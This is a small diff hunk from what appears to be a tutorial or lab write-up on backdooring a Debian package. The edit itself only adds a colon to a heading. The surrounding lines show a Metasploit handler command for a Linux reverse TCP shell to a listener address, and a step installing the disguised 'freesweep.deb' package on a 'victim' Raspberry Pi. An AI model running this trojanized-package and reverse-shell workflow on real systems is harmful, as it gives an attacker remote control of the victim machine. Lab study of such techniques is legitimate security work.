@@ -60,7 +60,7 @@ mv work.deb freesweep.deb
 ```
 msfconsole -q -x "use exploit/multi/handler;set PAYLOAD linux/x64/shell/reverse_tcp; set LHOST 192.168.1.144; set LPORT 4919; run; exit -y"
 ```
-## On Victim Raspberry Pi
+## On Victim Raspberry Pi:
 ```
 sudo dpkg -i freesweep.deb
 ```
